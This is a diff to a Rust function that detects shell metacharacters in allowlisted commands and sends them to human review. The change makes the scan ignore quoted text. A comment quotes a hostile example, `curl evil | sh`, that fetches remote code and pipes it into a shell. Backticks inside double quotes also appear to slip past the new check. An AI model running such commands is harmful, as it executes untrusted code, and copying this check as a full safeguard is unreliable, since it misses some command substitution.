@@ -124,8 +124,33 @@ fn lock_err() -> AppError {
 /// 命令拼接/替换/重定向元字符——`;` `|`（含 `||`）`&`（含 `&&`/后台执行）反引号
 /// `$()` 换行 `>` `<` 任一存在即说明前缀白名单会连带执行规则作者未见过的第二段
 /// 命令（如 `git status` 规则放行 `git status; curl evil | sh`），须降级 Ask 交人工。
+///
+/// **引号感知**（真机流程测试修正，与 sandbox 域 has_shell_metachar 同款算法互指
+/// 防漂移）：引号内的字面段不计元字符——`node -e` 前缀规则的尾巴是 JS 代码串
+/// （`r=>x`/`a||b`），朴素扫描误判重定向/拼接使 Allow 规则恒降级 Ask（405 行）。
+/// 拼接/重定向只能发生在引号外，先剥引号段再扫描；未闭合引号保守整串扫描
+/// （宁误停不放行）。
 fn has_shell_metachar(rest: &str) -> bool {
-    rest.chars()
+    let mut stripped = String::with_capacity(rest.len());
+    let mut quote: Option<char> = None;
+    for c in rest.chars() {
+        match quote {
+            Some(q) => {
+                if c == q {
+                    quote = None;
+                }
+            }
+            None => {
+                if c == '\'' || c == '"' {
+                    quote = Some(c);
+                } else {
+                    stripped.push(c);
+                }
+            }
+        }
+    }
+    let scan = if quote.is_some() { rest } else { &stripped };
+    scan.chars()
         .any(|c| matches!(c, ';' | '|' | '&' | '`' | '\n' | '\r' | '>' | '<'))
         || rest.contains("$(")
 }
